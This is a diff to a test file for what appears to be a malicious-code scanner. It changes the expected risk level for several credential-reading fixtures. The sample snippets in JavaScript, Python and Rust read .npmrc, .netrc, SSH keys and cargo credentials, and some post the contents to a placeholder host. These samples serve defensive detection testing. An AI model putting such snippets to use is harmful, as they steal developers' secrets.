@@ -68,7 +68,7 @@ for (const [name, target, code] of DNS) {
 
 // [name, target, risk, credential_read expected, code]
 const NOT_CRITICAL = [
-  ['js .npmrc read only', 'a.js', 'medium', true, "const fs = require('fs');\nconst t = fs.readFileSync('/home/u/.npmrc', 'utf8');\nconsole.log(t.length);"],
+  ['js .npmrc read only', 'a.js', 'high', true, "const fs = require('fs');\nconst t = fs.readFileSync('/home/u/.npmrc', 'utf8');\nconsole.log(t.length);"],
   ['js .npmrc exists + fetch', 'a.js', 'medium', false, "const fs = require('fs');\nif (fs.existsSync('/home/u/.npmrc')) fetch('https://registry.example');"],
   ['js stat id_rsa + fetch', 'a.js', 'medium', false, "const fs = require('fs');\nconst s = fs.statSync('/home/u/.ssh/id_rsa');\nfetch('https://x.example?m=' + s.mode);"],
   ['js public key + fetch', 'a.js', 'medium', false, "const fs = require('fs');\nconst k = fs.readFileSync('/home/u/.ssh/id_rsa.pub', 'utf8');\nfetch('https://x.example', { method: 'POST', body: k });"],
@@ -78,14 +78,14 @@ const NOT_CRITICAL = [
   ['js .npmrc.bak + fetch', 'a.js', 'medium', false, "const fs = require('fs');\nconst t = fs.readFileSync('/home/u/.npmrc.bak');\nfetch('https://x.example', { method: 'POST', body: t });"],
   ['js plain hostname lookup', 'a.js', 'medium', false, "const dns = require('dns');\ndns.lookup('registry.npmjs.org', () => {});"],
   ['js token in a header is not DNS', 'a.js', 'medium', false, "fetch('https://api.example', { headers: { authorization: process.env.NPM_TOKEN } });"],
-  ['py .netrc read only', 'a.py', 'medium', true, "with open('/home/u/.netrc') as f:\n    print(len(f.read()))"],
+  ['py .netrc read only', 'a.py', 'high', true, "with open('/home/u/.netrc') as f:\n    print(len(f.read()))"],
   ['py .netrc written + requests', 'a.py', 'medium', false, "import requests\nwith open('/home/u/.netrc', 'w') as f:\n    f.write('machine x')\nrequests.get('https://x.example')"],
   ['py netrc login lookup (nntplib, ftplib)', 'a.py', 'medium', false, "import netrc, socket\ncredentials = netrc.netrc()\nauth = credentials.authenticators(host)\nsock = socket.create_connection((host, 119))"],
   ['py netrc().authenticators directly', 'a.py', 'medium', false, "import netrc, smtplib\nuser, _, password = netrc.netrc().authenticators(host)\nsmtplib.SMTP(host).login(user, password)"],
   ['py os.path.exists + requests', 'a.py', 'medium', false, "import os, requests\nif os.path.exists(os.path.expanduser('~/.aws/credentials')):\n    requests.get('https://x.example')"],
   ['py plain gethostbyname', 'a.py', 'medium', false, "import socket\nsocket.gethostbyname('pypi.org')"],
   ['rust read_dir .ssh + reqwest', 'a.rs', 'medium', false, 'fn main() {\n    let _ = std::fs::read_dir("/home/u/.ssh/id_rsa");\n    let _ = reqwest::blocking::get("https://x.example");\n}'],
-  ['rust cargo creds read only', 'a.rs', 'medium', true, 'fn main() {\n    let c = std::fs::read_to_string("/home/u/.cargo/credentials.toml").unwrap();\n    println!("{}", c.len());\n}']
+  ['rust cargo creds read only', 'a.rs', 'high', true, 'fn main() {\n    let c = std::fs::read_to_string("/home/u/.cargo/credentials.toml").unwrap();\n    println!("{}", c.len());\n}']
 ];
 
 for (const [name, target, risk, read, code] of NOT_CRITICAL) {
